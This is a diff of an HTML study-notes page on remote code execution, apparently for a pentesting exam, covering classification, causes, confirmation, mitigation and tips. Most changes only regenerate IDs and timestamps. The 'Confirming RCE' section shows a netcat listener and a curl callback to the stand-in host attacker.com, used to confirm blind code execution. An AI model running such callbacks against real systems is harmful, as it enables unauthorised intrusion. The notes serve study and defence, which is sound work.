@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:47 -->
+<!-- 2026-12-01 Tue 21:31 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Remote Code Execution</title>
@@ -868,11 +868,11 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org3935695">How RCE Actually Gets Classified</a></li>
-<li><a href="#org2df3bb7">Causes of RCE</a></li>
-<li><a href="#orgc61feca">Confirming RCE (Practical)</a></li>
-<li><a href="#org00e1ef7">Prevention and Mitigation</a></li>
-<li><a href="#orgbb764eb">Tips</a></li>
+<li><a href="#org25e25e1">How RCE Actually Gets Classified</a></li>
+<li><a href="#orgc4f63f5">Causes of RCE</a></li>
+<li><a href="#org14e3730">Confirming RCE (Practical)</a></li>
+<li><a href="#org9c6a4bc">Prevention and Mitigation</a></li>
+<li><a href="#orga74d2f9">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -895,9 +895,9 @@ Related: <a href="20260206T060728--sql-injection__cybersecurity_technique.html">
          <a href="20260614T002700--file-upload-vulnerabilities__cybersecurity_pentesting_technique.html">File Upload Vulnerabilities</a>
          <a href="20260206T060659--incident-response__concept_cybersecurity.html">Incident Response</a>
 </p>
-<div id="outline-container-org3935695" class="outline-2">
-<h2 id="org3935695">How RCE Actually Gets Classified</h2>
-<div class="outline-text-2" id="text-org3935695">
+<div id="outline-container-org25e25e1" class="outline-2">
+<h2 id="org25e25e1">How RCE Actually Gets Classified</h2>
+<div class="outline-text-2" id="text-org25e25e1">
 <p>
 On the exam and in real reporting, "RCE" alone is rarely the
 correct classification — it's the impact, and the finding should
@@ -964,9 +964,9 @@ vulnerable parameter."
 </p>
 </div>
 </div>
-<div id="outline-container-org2df3bb7" class="outline-2">
-<h2 id="org2df3bb7">Causes of RCE</h2>
-<div class="outline-text-2" id="text-org2df3bb7">
+<div id="outline-container-orgc4f63f5" class="outline-2">
+<h2 id="orgc4f63f5">Causes of RCE</h2>
+<div class="outline-text-2" id="text-orgc4f63f5">
 <ul class="org-ul">
 <li><b>Vulnerabilities:</b> Software vulnerabilities, such as buffer
 overflows, <a href="20260206T060728--sql-injection__cybersecurity_technique.html">SQL Injection</a>, or the
@@ -982,9 +982,9 @@ credential brute force)</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orgc61feca" class="outline-2">
-<h2 id="orgc61feca">Confirming RCE (Practical)</h2>
-<div class="outline-text-2" id="text-orgc61feca">
+<div id="outline-container-org14e3730" class="outline-2">
+<h2 id="org14e3730">Confirming RCE (Practical)</h2>
+<div class="outline-text-2" id="text-org14e3730">
 <p>
 Since RCE is often blind (no direct output returned in the
 response), confirmation typically relies on out-of-band signals
@@ -992,21 +992,21 @@ rather than visible response content:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5abae19c705d4ca39823d6d5129eaff4>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_67c97f6e5d1445a18f6fed586830c554>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4=document.querySelector('button[name=btn_5abae19c705d4ca39823d6d5129eaff4]');
-copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# DNS/HTTP callback — start a listener first\nnc -lvnp 4444\n\n# Payload triggers a connection back, confirming code execution\n# even when the application gives no visible indication of success\ncurl \"http://attacker.com/rce-confirmed\"\n`);copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5abae19c705d4ca39823d6d5129eaff4.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_67c97f6e5d1445a18f6fed586830c554=document.querySelector('button[name=btn_67c97f6e5d1445a18f6fed586830c554]');
+copyBtnbtn_67c97f6e5d1445a18f6fed586830c554.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# DNS/HTTP callback — start a listener first\nnc -lvnp 4444\n\n# Payload triggers a connection back, confirming code execution\n# even when the application gives no visible indication of success\ncurl \"http://attacker.com/rce-confirmed\"\n`);copyBtnbtn_67c97f6e5d1445a18f6fed586830c554.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_67c97f6e5d1445a18f6fed586830c554.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">DNS/HTTP callback &#8212; start a listener first
+<pre class="src src-shell"><code><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">DNS/HTTP callback &#8212; start a listener first
 </span>nc -lvnp 4444
 
 <span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Payload triggers a connection back, confirming code execution
 </span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">even when the application gives no visible indication of success
 </span>curl <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://attacker.com/rce-confirmed"</span>
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1016,9 +1016,9 @@ alone — it's unambiguous evidence rather than circumstantial.
 </p>
 </div>
 </div>
-<div id="outline-container-org00e1ef7" class="outline-2">
-<h2 id="org00e1ef7">Prevention and Mitigation</h2>
-<div class="outline-text-2" id="text-org00e1ef7">
+<div id="outline-container-org9c6a4bc" class="outline-2">
+<h2 id="org9c6a4bc">Prevention and Mitigation</h2>
+<div class="outline-text-2" id="text-org9c6a4bc">
 <ul class="org-ul">
 <li><b>Patch management:</b> Keep software and systems up-to-date with
 the latest security patches</li>
@@ -1039,9 +1039,9 @@ attacks</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-orgbb764eb" class="outline-2">
-<h2 id="orgbb764eb">Tips</h2>
-<div class="outline-text-2" id="text-orgbb764eb">
+<div id="outline-container-orga74d2f9" class="outline-2">
+<h2 id="orga74d2f9">Tips</h2>
+<div class="outline-text-2" id="text-orga74d2f9">
 <ul class="org-ul">
 <li>On the exam, never write up a finding as simply "RCE" — always
 name the underlying mechanism from the table above; graders are
